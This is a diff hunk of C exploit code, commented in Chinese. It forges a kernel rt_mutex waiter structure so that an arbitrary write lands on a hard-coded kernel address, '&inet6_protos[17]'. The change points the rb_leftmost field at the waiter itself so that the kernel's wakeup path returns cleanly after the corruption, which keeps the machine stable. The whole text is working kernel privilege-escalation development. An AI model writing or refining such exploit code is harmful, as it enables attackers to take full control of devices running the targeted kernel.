@@ -2748,7 +2748,11 @@ static void stamp_waiter(void)
             uint64_t _tgt = 0xffffff800ac2df48ULL + 17ULL * 8ULL;   /* &inet6_protos[17] */
             *(uint64_t *)(buf + 0x28) = 0;      /* wait_lock（低32位=0 ⇒ trylock 成功） */
             *(uint64_t *)(buf + 0x38) = 0;      /* lk+0x10 rb_node = 0 */
-            *(uint64_t *)(buf + 0x40) = 0;      /* lk+0x18 rb_leftmost = 0 */
+            /* ★A592: leftmost 设成 waiter 自身 —— 反汇编 +0x7e4 的退出路径要求
+             * leftmost->lock == lock（waiter+0x38 已是 lk ✓）且 leftmost->task 可唤醒
+             * （waiter+0x30 = g_task ✓）⇒ 走 +0x820 wake_up_process → +0x828 unlock_irq → 干净返回。 */
+            *(uint64_t *)(buf + 0x40) = getenv("G12_LM_WAITER")
+                ? (g_stack_base + 0x3ce0UL) : 0;   /* lk+0x18 rb_leftmost */
             *(uint64_t *)(buf + 0x48) = getenv("G12_OWNER_TASK")
                 ? (uint64_t)g_task : 0;        /* lk+0x20 owner（★A587: 可设成合法 task 让唤醒路径通过） */
             *(uint64_t *)(buf + 0x80) = _proto; /* waiter.pc = 写入值 */
